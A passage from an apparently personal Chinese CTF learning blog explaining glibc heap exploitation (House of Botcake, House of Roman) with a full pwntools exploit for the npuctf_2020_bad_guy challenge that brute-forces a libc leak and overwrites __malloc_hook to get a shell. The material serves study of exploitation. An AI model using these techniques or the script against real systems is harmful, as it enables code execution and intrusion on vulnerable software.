class="number">0x10</span>)</span><br><span class="line"></span><br><span class="line">io.interactive()</span><br></pre></td></tr></table></figure>
+
+<h3 id="House-Of-Botcake"><a href="#House-Of-Botcake" class="headerlink" title="House Of Botcake"></a>House Of Botcake</h3><h4 id="house-of-botcake-的利用背景："><a href="#house-of-botcake-的利用背景：" class="headerlink" title="house_of_botcake 的利用背景："></a>house_of_botcake 的利用背景：</h4><p>在 Glibc 2.28 及以前，Tcache 几乎是在裸奔。当你 <code>free(chunk)</code> 时，系统根本不管这个 chunk 是不是已经在 Tcache 里了。所以只要连续 <code>free(A); free(A);</code>，就能造成 Double Free，让 chunk 的 <code>fd</code> 指向自己，轻松实现 Tcache Poisoning。</p>
+<p>glibc 2.29 开始，Tcache 的结构中引入了 <code>key</code> 字段（指向对应 tcache 结构体自身的指针）。当释放 chunk 到 tcache 时，系统会遍历该单向链表检查 <code>key</code>，从而直接缓解了传统的 Tcache Dup（Double Free）。House of Botcake 通过将 chunk 隐藏在 Unsorted Bin 的合并块中，完美绕过了这个 <code>key</code> 的检查，是这个大版本区间内的核心利用手法。  </p>
+<h4 id="house-of-botcake-的利用情况："><a href="#house-of-botcake-的利用情况：" class="headerlink" title="house_of_botcake 的利用情况："></a>house_of_botcake 的利用情况：</h4><p>存在 UAF 等空指针漏洞</p>
+<p>edit 次数被限制</p>
+<h4 id="house-of-botcake-利用思路："><a href="#house-of-botcake-利用思路：" class="headerlink" title="house_of_botcake 利用思路："></a>house_of_botcake 利用思路：</h4><p>假设你有两个相邻的堆块：Chunk A (低地址) 和 Chunk B (高地址，目标块)。你的目标是对 Chunk B 进行 Double Free。</p>
+<ol>
+<li>首先连续释放 7 个同等大小的 chunk，讲 chunkB 对应的 tcachebin 链表填满</li>
+<li>free(chunkB)可以把 chunkB 放置到 UnSortedbin 当中，UnSortedbin 不会存在 tcachebin 的 key 字段</li>
+<li>free(chunkA)触发合并，使得 chunkA 也进入到 UnSortedbin，与 chunkB 合并成一个大的 UnSorstedbin</li>
+<li>腾出 Tcachebin 空间，进行一次 malloc，让满载的 tcache 腾出一个空位</li>
+<li>利用 UAF 再次释放 chunkB，此时 B 会进行 Tcachbin 检测：Glibc 检查 <code>B-&gt;key</code> 是否等于 <code>tcache</code>。由于 Chunk B 之前是进入 Unsorted Bin 并被合并的，它的 <code>key</code> 根本就没被设置过，所以 <code>B-&gt;key != tcache</code>。检查通过， Glibc 以为这是一个新鲜的 chunk，会将它放入 Tcache 中。</li>
+<li>最终结果导致堆情况如下：</li>
+</ol>
+<ul>
+<li><strong>Chunk B 存在于 Tcache 中</strong>，我们可以对他随意分配。</li>
+<li><strong>Chunk B 同时也包裹在那个巨大的 Unsorted Bin chunk 里面</strong>。</li>
+</ul>
+<p>接下来只需要把那个巨大的 Unsorted Bin chunk 申请出来，就可以直接覆写包含在其中的 Chunk B 的内存。由于 Chunk B 现在在 Tcache 链表里，覆写它的前 8 个字节，就等于篡改了 Tcache 的 <code>fd</code> 指针，从而实现了任意地址分配。</p>
+<h4 id="为什么要制造堆重叠？"><a href="#为什么要制造堆重叠？" class="headerlink" title="为什么要制造堆重叠？"></a>为什么要制造堆重叠？</h4><p>其实我在这里有一点疑惑：既然 Chunk B 掉进 Unsorted Bin 之后就没有 <code>key</code> 了，那我不合并，直接再 <code>free(B)</code> 一次不行吗？为什么非要搭上一个 Chunk A 去触发合并呢？</p>
+<p>制造合并堆块的根本目的，不仅仅是为了绕过检查，更是为了达成堆利用创造出 Overlapping Chunks</p>
+<p>绕过 <code>key</code> 检查只是手段，而内存重叠才是我们为了劫持控制流真正想要的结果。</p>
+<h5 id="1-假设不合并，会发生什么？"><a href="#1-假设不合并，会发生什么？" class="headerlink" title="1. 假设不合并，会发生什么？"></a>1. 假设不合并，会发生什么？</h5><p>如果只释放 Chunk B 到 Unsorted Bin，然后直接利用 UAF 再次 <code>free(B)</code>，虽然绕过了 Tcache 的 <code>key</code> 检查，B 会进入 Tcache。此时 B 既在 Unsorted Bin，又在 Tcache 中。 这确实是一个 Double Free，但是你很难利用它。 因为当你再次 <code>malloc</code> 把 B 申请出来时，你想要修改它的 <code>fd</code> 指针来实现 Tcache Poisoning。但在你申请它的瞬间，它就从 free 状态变成了 allocated 状态，你需要下一次再去编辑它，这往往受限于程序本身的逻辑，比如有的题目只能写一次，或者不允许直接编辑堆块。(换句话来说，如果题目没有限制 edit 的次数，我们就可以不考虑制造堆重叠)</p>
+<h5 id="2-合并"><a href="#2-合并" class="headerlink" title="2. 合并"></a>2. 合并</h5><p>加入 Chunk A 并触发合并后，情况发生了质变。</p>
+<p>当 Chunk A 和 Chunk B 合并成一个巨大的堆块（我们称之为 Chunk A+B）时，Glibc 的视角发生了变化：</p>
+<ul>
+<li>Glibc 认为：现在 Unsorted Bin 里只有一个巨大的空闲块 Chunk A+B。原本属于 Chunk B 的那片内存，现在变成了这个巨大堆块的 user_data 的一部分。</li>
+</ul>
+<p>此时，我们利用漏洞再次 <code>free(B)</code>，把 B 塞进 Tcache。</p>
+<p>它既是挂在 Unsorted Bin 里的 <code>Chunk A+B</code>，也是挂在 Tcache 里的 <code>Chunk B</code>，而且物理位置完全被包裹在 <code>Chunk A+B</code> 的内部。</p>
+<h5 id="3-获得合法修改-Tcache-fd-指针的权限。"><a href="#3-获得合法修改-Tcache-fd-指针的权限。" class="headerlink" title="3. 获得合法修改 Tcache fd 指针的权限。"></a>3. 获得合法修改 Tcache <code>fd</code> 指针的权限。</h5><ol>
+<li>申请大块：你发送请求，<code>malloc</code> 一个和 Chunk A+B 尺寸匹配的内存。</li>
+<li>篡改 chunkB_fd：现在你拥有了这整块巨大内存的合法写入权,由于 Chunk B 被包裹在里面，你可以像往常输入普通字符串一样，直接向这块内存写入数据。我们可以把 chunkB 的 fd 指针修改成 <code>__free_hook</code>、<code>system</code> 的 GOT 表，或者是某个保存返回地址的栈空间。</li>
+<li>任意地址分配：接下来只需要再 <code>malloc</code> 两次Chunk B 的大小，利用 Tcache Poisoning 第二次 <code>malloc</code> 返回的指针就会直接指向你刚才伪造的目标地址。show 的时候就可以泄露出 heap_base</li>
+</ol>
+<h3 id="House-Of-Roman："><a href="#House-Of-Roman：" class="headerlink" title="House Of Roman："></a>House Of Roman：</h3><p>House of Roman 是一种非常经典且具有挑战性的高级堆利用手法。它的核心是：在没有任何信息泄露的情况下，通过概率爆破，通常是 1&#x2F;16 的成功率，实现相对地址覆盖，最终获取远程代码执行。</p>
+<p>这项技术由安全研究员 Roman 提出，主要针对缺少 puts、printf 等打印输出功能，导致攻击者无法获取 Libc 基址的极端情况。  </p>
+<p>House of Roman 的本质是组合拳。由于没有地址泄露，我们无法得知 ASLR 也就是地址空间布局随机化加载的 Libc 绝对地址。但是，堆块在特定状态下（如被放入 Unsorted Bin 时），其 fd 和 bk 指针会指向 Libc 内部的 main_arena + 固定偏移。  </p>
+<p>而 House of Roman 巧妙地利用了这一点：  </p>
+<ul>
+<li><strong>ASLR 的弱点</strong>：ASLR 虽然随机化了基址，但由于内存页对齐（4KB），地址的最低 12 位（即后 3 个十六进制字符）是固定不变的。</li>
+<li><strong>局部覆盖（Partial Overwrite）</strong>：我们不覆写完整的 8 字节指针，只利用 Use-After-Free (UAF) 覆写指针的最低 2 个字节。这需要猜测半个字节（4 bits），即 16 种可能，所以成功率为 1&#x2F;16。</li>
+</ul>
+<p>见过比较主流的几种方式是在缺少 UAF的情况下利用 fastbin 和 UnSortedbin 构造一个堆重叠，利用堆重叠把 fd 的低地址修改为 0x85dd 例如：<code>edit(1, 0x22, b&#39;a&#39; * 0x10 + p64(0) + p64(0x71) + b&#39;\xdd\x85&#39;)</code></p>
+<p>在 <em>IO_2_1_stdout</em> 结构体上方偏移约 0x43 字节的地方，内存中通常存在类似 0x000000000000007f 的数据，这是由地址位错位产生的。这个伪造块的地址通常以 0x5ed 或 0x5dd 结尾。我们主要爆破的就是倒数第四个字节。在利用 <em>IO_stdout_2_1</em> 泄露 libc_base 之后就可以去篡改 malloc_hook 为 one_gadgets。</p>
+<h4 id="例-npuctf-2020-bad-guy："><a href="#例-npuctf-2020-bad-guy：" class="headerlink" title="例 npuctf_2020_bad_guy："></a>例 npuctf_2020_bad_guy：</h4><p>放个 exp，不理解的时候看看过程：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br><span class="line">89</span><br><span class="line">90</span><br><span class="line">91</span><br><span class="line">92</span><br><span class="line">93</span><br><span class="line">94</span><br><span class="line">95</span><br><span class="line">96</span><br><span class="line">97</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line">context.arch = <span class="string">&#x27;amd64&#x27;</span></span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&#x27;x64libc-2.23.so&#x27;</span>)</span><br><span class="line"><span class="comment"># libc = ELF(&#x27;/home/kali/Desktop/glibc-all-in-one/libs/2.23-0ubuntu3_amd64/libc-2.23.so&#x27;)</span></span><br><span class="line"></span><br><span class="line">ru = <span class="keyword">lambda</span> s : p.recvuntil(s)</span><br><span class="line">sn = <span class="keyword">lambda</span> s : p.send(s)</span><br><span class="line">sla = <span class="keyword">lambda</span> r, s : p.sendlineafter(r, s)</span><br><span class="line">sa = <span class="keyword">lambda</span> r, s : p.sendafter(r, s)</span><br><span class="line">sl = <span class="keyword">lambda</span> s : p.sendline(s)</span><br><span class="line">rv = <span class="keyword">lambda</span> s : p.recv(s)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">alloc</span>(<span class="params">index, size, content</span>):</span><br><span class="line">    sla(<span class="string">b&#x27;&gt;&gt; &#x27;</span>, <span class="string">b&#x27;1&#x27;</span>)</span><br><span class="line">    sla(<span class="string">b&#x27;Index :&#x27;</span>, <span class="built_in">str</span>(index).encode())</span><br><span class="line">    sla(<span class="string">b&#x27;size: &#x27;</span>, <span class="built_in">str</span>(size).encode())</span><br><span class="line">    sa(<span class="string">b&#x27;Content:&#x27;</span>, content)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">edit</span>(<span class="params">index, size, content</span>):</span><br><span class="line">    sla(<span class="string">b&#x27;&gt;&gt; &#x27;</span>, <span class="string">b&#x27;2&#x27;</span>)</span><br><span class="line">    sla(<span class="string">b&#x27;Index :&#x27;</span>, <span class="built_in">str</span>(index).encode())</span><br><span class="line">    sla(<span class="string">b&#x27;size: &#x27;</span>, <span class="built_in">str</span>(size).encode())</span><br><span class="line">    sa(<span class="string">b&#x27;content:&#x27;</span>, content)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">delete</span>(<span class="params">index</span>):</span><br><span class="line">    sla(<span class="string">b&#x27;&gt;&gt; &#x27;</span>, <span class="string">b&#x27;3&#x27;</span>)</span><br><span class="line">    sla(<span class="string">b&#x27;Index :&#x27;</span>, <span class="built_in">str</span>(index).encode())</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">exp</span>():</span><br><span class="line">    alloc(<span class="number">0</span>, <span class="number">0x10</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">1</span>, <span class="number">0x10</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">2</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">3</span>, <span class="number">0x10</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    delete(<span class="number">2</span>)</span><br><span class="line"></span><br><span class="line">    edit(<span class="number">0</span>, <span class="number">0x20</span>, <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">0x10</span> + p64(<span class="number">0</span>) + p64(<span class="number">0x91</span>))</span><br><span class="line"></span><br><span class="line">    delete(<span class="number">1</span>)</span><br><span class="line"></span><br><span class="line">    alloc(<span class="number">1</span>, <span class="number">0x10</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    edit(<span class="number">1</span>, <span class="number">0x22</span>, <span class="string">b&#x27;a&#x27;</span> * <span class="number">0x10</span> + p64(<span class="number">0</span>) + p64(<span class="number">0x71</span>) + <span class="string">b&#x27;\xdd\x85&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">2</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="comment">#       padding	      flag     read_buf   write_buf</span></span><br><span class="line">    layout = [</span><br><span class="line">        <span class="string">&#x27;\x00&#x27;</span> * <span class="number">0x33</span>, <span class="number">0xfbad1800</span>, <span class="number">0</span>, <span class="number">0</span>, <span class="number">0</span>, <span class="string">b&#x27;\x58&#x27;</span></span><br><span class="line">    ]</span><br><span class="line"></span><br><span class="line">    alloc(<span class="number">3</span>, <span class="number">0x60</span>, flat(layout))</span><br><span class="line"></span><br><span class="line">    one_gadgets = [<span class="number">0x45206</span>, <span class="number">0x4525a</span>, <span class="number">0xef9f4</span>, <span class="number">0xf0897</span>]</span><br><span class="line">    one_gadgets_buu = [<span class="number">0x45216</span>, <span class="number">0x4526a</span>, <span class="number">0xf02a4</span>, <span class="number">0xf1147</span>]</span><br><span class="line"></span><br><span class="line">    libc_base = u64(rv(<span class="number">8</span>)) - libc.sym[<span class="string">&#x27;_IO_2_1_stdout_&#x27;</span>] - <span class="number">131</span></span><br><span class="line">    malloc_hook = libc_base + libc.sym[<span class="string">&#x27;__malloc_hook&#x27;</span>]</span><br><span class="line">    one = libc_base + one_gadgets_buu[<span class="number">3</span>]</span><br><span class="line"></span><br><span class="line">    success(<span class="string">&#x27;libc_base -&gt; &#123;&#125;&#x27;</span>.<span class="built_in">format</span>(<span class="built_in">hex</span>(libc_base)))</span><br><span class="line"></span><br><span class="line">    <span class="comment">#uaf</span></span><br><span class="line">    alloc(<span class="number">0</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">0</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">1</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">2</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">3</span>, <span class="number">0x30</span>, <span class="string">b&#x27;a&#x27;</span>) <span class="comment">#avoid merge</span></span><br><span class="line"></span><br><span class="line">    edit(<span class="number">0</span>, <span class="number">0x70</span>, <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">0x60</span> + p64(<span class="number">0</span>) + p64(<span class="number">0xe1</span>))</span><br><span class="line"></span><br><span class="line">    delete(<span class="number">1</span>)</span><br><span class="line">    alloc(<span class="number">1</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">3</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    delete(<span class="number">3</span>)</span><br><span class="line">    edit(<span class="number">2</span>, <span class="number">0x8</span>, p64(malloc_hook - <span class="number">0x23</span>))</span><br><span class="line"></span><br><span class="line">    alloc(<span class="number">0</span>, <span class="number">0x60</span>, <span class="string">b&#x27;a&#x27;</span>)</span><br><span class="line">    alloc(<span class="number">0</span>, <span class="number">0x60</span>, <span class="string">b&#x27;\x00&#x27;</span> * <span class="number">0x13</span> + p64(one))</span><br><span class="line"></span><br><span class="line">    sla(<span class="string">b&#x27;&gt;&gt; &#x27;</span>, <span class="string">b&#x27;1&#x27;</span>)</span><br><span class="line">    sla(<span class="string">b&#x27;Index :&#x27;</span>, <span class="string">b&#x27;0&#x27;</span>)</span><br><span class="line">    sla(<span class="string">b&#x27;size: &#x27;</span>, <span class="string">b&#x27;20&#x27;</span>)</span><br><span class="line"></span><br><span class="line">    p.interactive()</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    <span class="keyword">while</span> <span class="literal">True</span>:</span><br><span class="line">        <span class="keyword">try</span>:</span><br><span class="line">            <span class="comment"># p = process(&#x27;./npuctf&#x27;)</span></span><br><span class="line">            p = remote(<span class="string">&#x27;node5.buuoj.cn&#x27;</span>, <span class="number">27278</span>)</span><br><span class="line">            exp()</span><br><span class="line">            <span class="keyword">break</span></span><br><span class="line">        <span class="keyword">except</span>:</span><br><span class="line">            p.close()</span><br></pre></td></tr></table></figure>
+
+
+    </div>
+    <footer class="article-footer">
+        <a class="article-category-link" href="/HFTTC.github.io/categories/Notes/" title="Notes" data-aos="zoom-in">Notes</a>
+
+    </footer>
+  </div>
+    <nav id="article-nav" aria-label="Article navigation" data-aos="fade-up">
+      <div class="article-nav-link-wrap left">
+          <img data-src="/HFTTC.github.io/images/pwn/covers/iofile-heap-arsenal.jpg" data-sizes="auto" alt="IO_FILE 系列：堆 pwn 利用集结" class="lazyload">
+        <a href="/HFTTC.github.io/2026/12/08/iofile-heap-arsenal/" aria-label="前一篇: IO_FILE 系列：堆 pwn 利用集结" title="前一篇: IO_FILE 系列：堆 pwn 利用集结"></a>
+        <div class="article-nav-caption">前一篇</div>
+        <h3 class="article-nav-title">
+            IO_FILE 系列：堆 pwn 利用集结
+        </h3>
+      </div>
+    <div class="article-nav-link-wrap right">
+        <img data-src="/HFTTC.github.io/images/pwn/covers/libc-base-tricks.jpg" data-sizes="auto" alt="计算 libc_base 的几种奇思妙想" class="lazyload">
+      <a href="/HFTTC.github.io/2026/12/08/libc-base-tricks/" aria-label="后一篇: 计算 libc_base 的几种奇思妙想"  title="后一篇: 计算 libc_base 的几种奇思妙想"></a>
+      <div class="article-nav-caption">后一篇</div>
+      <h3 class="article-nav-title">
+          计算 libc_base 的几种奇思妙想
+      </h3>
+    </div>
+  </nav>
+
+</article>
+
+  <section id="comments" data-aos="fade-up">
+    <div class="comment-header">
+        
+      <h2 class="comment-title">说些什么吧！</h2>
+      <div class="comment-selector">
+        <div class="comment-selector-wrap">
+            <div class="selector-item" data-selector="utterances">
+              <span>utterances</span>
+            </div>
+        </div>
+      </div>
+    </div>
+    <div class="comment-content">
+          <div class="comment utterances-comment" data-aos="fade-up"
+            id="utterances-comment">
+          </div>
+    </div>
+  </section>
+
+
+</section>
+        </div>
+        <footer id="footer" aria-label="Site footer">
+  <div style="width: 100%; overflow: hidden">
+    <div class="footer-line"></div>
+  </div>
+  <div id="footer-info">
+    <div>
+      <span class="icon-copyright"></span>
+        2020-2026
+        <span class="footer-info-sep rotate"></span>
+      HFTTC
+    </div>
+      <div>
+        基于&nbsp;<a href="https://hexo.io/" rel="noopener nofollow noreferrer" target="_blank">Hexo</a>&nbsp;
+        Theme.<a href="https://github.com/D-Sketon/hexo-theme-reimu" rel="noopener nofollow noreferrer" target="_blank">Reimu</a>
+      </div>
+      <div>
+        <span class="icon-brush"></span>
+        326.6k
+        &nbsp;|&nbsp;
+        <span class="icon-coffee"></span>
+        26:41
+      </div>
+      <div>
+        <span class="icon-eye"></span>
+        <span id="busuanzi_container_site_pv">总访问量&nbsp;<span id="busuanzi_value_site_pv"></span></span>
+        &nbsp;|&nbsp;
+        <span class="icon-user"></span>
+        <span id="busuanzi_container_site_uv">总访客量&nbsp;<span id="busuanzi_value_site_uv"></span></span>
+      </div>
+  </div>
+</footer>
+
+          <div class="sidebar-top">
+            <div class="sidebar-top-taichi rotate"></div>
+            <div class="arrow-up"></div>
+          </div>
+        <div id="mask" class="hide"></div>
+      </div>
+      <nav id="mobile-nav" aria-label="Mobile navigation">
+  <div class="sidebar-wrap">
+        <div class="sidebar-toc-sidebar"><h3 class="toc-title">文章目录</h3>
+<div class="sidebar-toc-wrapper toc-div-class" >
+    <ol class="toc"><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Force%EF%BC%9A"><span class="toc-number">1.</span> <span class="toc-text">House Of Force：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#House-Of-Force-%E7%9A%84%E5%88%A9%E7%94%A8%E6%8A%80%E5%B7%A7"><span class="toc-number">1.1.</span> <span class="toc-text">House Of Force 的利用技巧</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B%EF%BC%9Agyctf-2020-force-House-of-Force-%E5%8A%AB%E6%8C%81-malloc-hook"><span class="toc-number">1.2.</span> <span class="toc-text">例：gyctf_2020_force(House of Force&amp;劫持 malloc_hook)</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Spirit%EF%BC%9A"><span class="toc-number">2.</span> <span class="toc-text">House Of Spirit：</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Einherjar"><span class="toc-number">3.</span> <span class="toc-text">House Of Einherjar:</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%9D%A1%E4%BB%B6%EF%BC%9A"><span class="toc-number">3.1.</span> <span class="toc-text">利用条件：</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">3.2.</span> <span class="toc-text">利用思路：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E6%94%BE%E4%B8%AA-exp-%E7%9C%8B%E7%9C%8B%E5%88%A9%E7%94%A8%E8%BF%87%E7%A8%8B%EF%BC%9A"><span class="toc-number">3.3.</span> <span class="toc-text">放个 exp 看看利用过程：</span></a></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Botcake"><span class="toc-number">4.</span> <span class="toc-text">House Of Botcake</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E7%9A%84%E5%88%A9%E7%94%A8%E8%83%8C%E6%99%AF%EF%BC%9A"><span class="toc-number">4.1.</span> <span class="toc-text">house_of_botcake 的利用背景：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E7%9A%84%E5%88%A9%E7%94%A8%E6%83%85%E5%86%B5%EF%BC%9A"><span class="toc-number">4.2.</span> <span class="toc-text">house_of_botcake 的利用情况：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#house-of-botcake-%E5%88%A9%E7%94%A8%E6%80%9D%E8%B7%AF%EF%BC%9A"><span class="toc-number">4.3.</span> <span class="toc-text">house_of_botcake 利用思路：</span></a></li><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%B8%BA%E4%BB%80%E4%B9%88%E8%A6%81%E5%88%B6%E9%80%A0%E5%A0%86%E9%87%8D%E5%8F%A0%EF%BC%9F"><span class="toc-number">4.4.</span> <span class="toc-text">为什么要制造堆重叠？</span></a><ol class="toc-child"><li class="toc-item toc-level-5"><a class="toc-link" href="#1-%E5%81%87%E8%AE%BE%E4%B8%8D%E5%90%88%E5%B9%B6%EF%BC%8C%E4%BC%9A%E5%8F%91%E7%94%9F%E4%BB%80%E4%B9%88%EF%BC%9F"><span class="toc-number">4.4.1.</span> <span class="toc-text">1. 假设不合并，会发生什么？</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#2-%E5%90%88%E5%B9%B6"><span class="toc-number">4.4.2.</span> <span class="toc-text">2. 合并</span></a></li><li class="toc-item toc-level-5"><a class="toc-link" href="#3-%E8%8E%B7%E5%BE%97%E5%90%88%E6%B3%95%E4%BF%AE%E6%94%B9-Tcache-fd-%E6%8C%87%E9%92%88%E7%9A%84%E6%9D%83%E9%99%90%E3%80%82"><span class="toc-number">4.4.3.</span> <span class="toc-text">3. 获得合法修改 Tcache fd 指针的权限。</span></a></li></ol></li></ol></li><li class="toc-item toc-level-3"><a class="toc-link" href="#House-Of-Roman%EF%BC%9A"><span class="toc-number">5.</span> <span class="toc-text">House Of Roman：</span></a><ol class="toc-child"><li class="toc-item toc-level-4"><a class="toc-link" href="#%E4%BE%8B-npuctf-2020-bad-guy%EF%BC%9A"><span class="toc-number">5.1.</span> <span class="toc-text">例 npuctf_2020_bad_guy：</span></a></li></ol></li></ol>
+</div>
+</div>
+        <div class="sidebar-common-sidebar hidden"><div class="sidebar-author">
+  <img data-src="/HFTTC.github.io/avatar/head.jpg" data-sizes="auto" alt="HFTTC" class="lazyload">
+  <div class="sidebar-author-name">HFTTC</div>
+  <div class="sidebar-description">心之所向，无问西东</div>
+</div>
+<div class="sidebar-state">
+  <div class="sidebar-state-article">
+    <div>文章</div>
+    <div class="sidebar-state-number">163</div>
+  </div>
+</div>
+<div class="sidebar-social" >
+    <div class="icon-github sidebar-social-icon">
+      <a href=https://github.com/IDCM-svg itemprop="url" target="_blank" aria-label="github" rel="noopener nofollow noreferrer"></a>
+    </div>
+</div>
+<div class="sidebar-menu">
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/" aria-label="首页"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">首页</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/catalog" aria-label="目录"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">目录</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/notice" aria-label="公告"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">公告</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/friend" aria-label="友链"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">友链</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/archives" aria-label="归档"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">归档</div>
+      </div>
+      <div class="sidebar-menu-link-wrap">
+        <a class="sidebar-menu-link-dummy" href="/HFTTC.github.io/about" aria-label="关于"></a>
+          <div class="sidebar-menu-icon icon rotate">
+              &#xe62b;
+          </div>
+        <div class="sidebar-menu-link">关于</div>
+      </div>
+</div>
+</div>
+  </div>
+      <div class="sidebar-btn-wrapper">
+        <div class="sidebar-toc-btn current"></div>
+        <div class="sidebar-common-btn"></div>
+      </div>
+</nav>
+
+    </div>
+      <div class="site-search">
+        <div class="reimu-popup popup">
+          <div class="reimu-search">
+            <div class="reimu-search-input-icon"></div>
+            <div id="reimu-search-input"></div>
+            <div class="popup-btn-close"></div>
+          </div>
+          <div class="reimu-results">
+            <div id="reimu-stats"></div>
+            <div id="reimu-hits"></div>
+            <div id="reimu-pagination" class="reimu-pagination"></div>
+          </div>
+          <img class="reimu-bg" src="/HFTTC.github.io/images/reimu.png" loading="lazy" decoding="async" fetchpriority="low"/>
+        </div>
+      </div>
+    
+<script src="https://npm.webcache.cn/lazysizes@5.3.2/lazysizes.min.js" integrity="sha384-3gT&#x2F;vsepWkfz&#x2F;ff7PpWNUeMzeWoH3cDhm&#x2F;A8jM7ouoAK0&#x2F;fP&#x2F;9bcHHR5kHq2nf+e" crossorigin="anonymous"></script>
+
+
+<script src="/HFTTC.github.io/js/lazyload-local.js"></script>
+
+
